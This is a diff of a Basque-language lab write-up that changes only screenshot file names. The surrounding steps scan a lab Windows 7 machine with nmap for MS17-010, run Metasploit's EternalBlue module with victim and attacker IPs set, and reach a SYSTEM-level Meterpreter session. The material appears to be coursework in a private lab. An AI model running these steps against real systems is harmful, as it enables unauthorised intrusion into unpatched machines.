@@ -56,27 +56,27 @@ Sare eta Partekatze Zentroan fitxategiak eta inprimagailuak partekatzeko aukera 
 ### 5. urratsa: Portuen eta zerbitzuen eskaneoa (`nmap -sV`)
 Kali Linuxetik (`192.168.56.10`) `nmap -sV -p 80,445 --script smb-vuln-ms17-010 192.168.56.30` exekutatu dugu. Bi portuak (`80/tcp` eta `445/tcp`) irekita daudela eta `ms17-010` ahultasuna daukala ikusten da:
 
-![4. captura - Nmap Zerbitzuen Eskaneoa](./img/HACKING2-2-2.png)
+![4. captura - Nmap Zerbitzuen Eskaneoa](./img/HACKING2-2.png)
 
 ### 6. urratsa: MS17-010 ahultasunaren egiaztapen zehatza
 `nmap -p 445 --script smb-vuln-ms17-010 192.168.56.30` komandoarekin ahultasunaren xehetasunak atera ditugu: `CVE-2017-0143` eta arrisku-maila altua (`Risk factor: HIGH`):
 
-![5. captura - Nmap MS17-010 Egiaztapena](./img/HACKING2-1_2.png)
+![5. captura - Nmap MS17-010 Egiaztapena](./img/HACKING2-1.png)
 
 ### 7. urratsa: Metasploit Framework abiarazi
 Ahultasuna baieztatuta, terminalean `msfconsole` komandoa exekutatu dugu Metasploit irekitzeko:
 
-![6. captura - Metasploit Hasiera](./img/HACKING2-3_2.png)
+![6. captura - Metasploit Hasiera](./img/HACKING2-3.png)
 
 ### 8. urratsa: EternalBlue exploit-a konfiguratu eta jaurti
 `exploit/windows/smb/ms17_010_eternalblue` modulua hautatu dugu, biktimaren (`RHOSTS 192.168.56.30`) eta erasotzailearen (`LHOST 192.168.56.10`) IPak jarri ditugu eta `exploit` exekutatu dugu:
 
-![7. captura - Metasploit Exploit Konfigurazioa](./img/HACKING2-4_2.png)
+![7. captura - Metasploit Exploit Konfigurazioa](./img/HACKING2-4.png)
 
 ### 9. urratsa: Sistemaren kontrol osoa (`Meterpreter`)
 Exploit-a ondo atera ondoren (`WIN`), **Meterpreter** saioa ireki zaigu. Barruan `getuid` eta `sysinfo` exekutatu ditugu, eta Windows 7 makinan pribilegio gorenekin (`NT AUTHORITY\SYSTEM`) sartu garela frogatu dugu:
 
-![8. captura - Meterpreter Saioa eta Kontrol Osoa](./img/HACKING2-5_2.png)
+![8. captura - Meterpreter Saioa eta Kontrol Osoa](./img/HACKING2-5.png)
 
 ---
 
